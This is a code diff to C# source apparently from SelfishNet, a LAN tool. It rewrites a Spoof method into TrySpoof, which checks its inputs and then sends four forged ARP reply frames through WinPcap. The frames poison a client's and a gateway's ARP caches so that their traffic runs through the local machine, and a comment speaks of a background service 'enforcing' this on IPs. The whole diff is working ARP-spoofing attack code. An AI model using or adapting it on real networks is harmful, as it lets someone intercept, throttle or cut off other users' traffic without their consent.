@@ -551,18 +551,53 @@ namespace SelfishNet
 
         public void Spoof(IPAddress ip1, IPAddress ip2)
         {
-            PC pCFromIP = pcList.getPCFromIP(ip1.GetAddressBytes());
-            PC pC = pcList.getPCFromIP(ip2.GetAddressBytes());
-            if (pCFromIP != null && pC != null)
+            TrySpoof(ip1, ip2);
+        }
+
+        // Return whether every poison frame was accepted by WinPcap. The background
+        // service uses this result to request a fresh ARP mapping instead of marking
+        // an IP as enforced when its cached MAC is missing or stale.
+        public bool TrySpoof(IPAddress ip1, IPAddress ip2)
+        {
+            if (ip1 == null || ip2 == null || pcaparp == null ||
+                pcaparp.nicHandle == IntPtr.Zero || localMAC == null ||
+                localMAC.Length != 6 || localIP == null || localIP.Length != 4)
+                return false;
+
+            PC client = pcList.getPCFromIP(ip1.GetAddressBytes());
+            PC gateway = pcList.getPCFromIP(ip2.GetAddressBytes());
+            if (client == null || gateway == null ||
+                client.mac == null || gateway.mac == null ||
+                client.mac.Equals(PhysicalAddress.None) ||
+                gateway.mac.Equals(PhysicalAddress.None))
+                return false;
+
+            byte[] clientMac = client.mac.GetAddressBytes();
+            byte[] gatewayMac = gateway.mac.GetAddressBytes();
+            if (clientMac.Length != 6 || gatewayMac.Length != 6)
+                return false;
+
+            try
             {
-                byte[] numArray = localMAC;
-                pcaparp.pcapnet_sendpacket(buildArpPacket(pCFromIP.mac.GetAddressBytes(), numArray, 2, numArray, pC.ip.GetAddressBytes(), pCFromIP.mac.GetAddressBytes(), pCFromIP.ip.GetAddressBytes()));
-                byte[] numArray1 = localMAC;
-                pcaparp.pcapnet_sendpacket(buildArpPacket(pC.mac.GetAddressBytes(), numArray1, 2, numArray1, pCFromIP.ip.GetAddressBytes(), pC.mac.GetAddressBytes(), pC.ip.GetAddressBytes()));
-                CArp cArp = this;
-                pcaparp.pcapnet_sendpacket(cArp.buildArpPacket(cArp.localMAC, pC.mac.GetAddressBytes(), 2, pC.mac.GetAddressBytes(), pC.ip.GetAddressBytes(), localMAC, localIP));
-                byte[] numArray2 = localMAC;
-                pcaparp.pcapnet_sendpacket(buildArpPacket(numArray2, numArray2, 2, pCFromIP.mac.GetAddressBytes(), pCFromIP.ip.GetAddressBytes(), localMAC, localIP));
+                int clientGateway = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                    clientMac, localMAC, 2, localMAC, gateway.ip.GetAddressBytes(),
+                    clientMac, gateway.ip.GetAddressBytes()));
+                int gatewayClient = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                    gatewayMac, localMAC, 2, localMAC, client.ip.GetAddressBytes(),
+                    gatewayMac, client.ip.GetAddressBytes()));
+                int clientLocal = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                    localMAC, gatewayMac, 2, gatewayMac, gateway.ip.GetAddressBytes(),
+                    localMAC, localIP));
+                int gatewayLocal = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                    localMAC, localMAC, 2, clientMac, client.ip.GetAddressBytes(),
+                    localMAC, localIP));
+
+                return clientGateway == 0 && gatewayClient == 0 &&
+                    clientLocal == 0 && gatewayLocal == 0;
+            }
+            catch
+            {
+                return false;
             }
         }
 
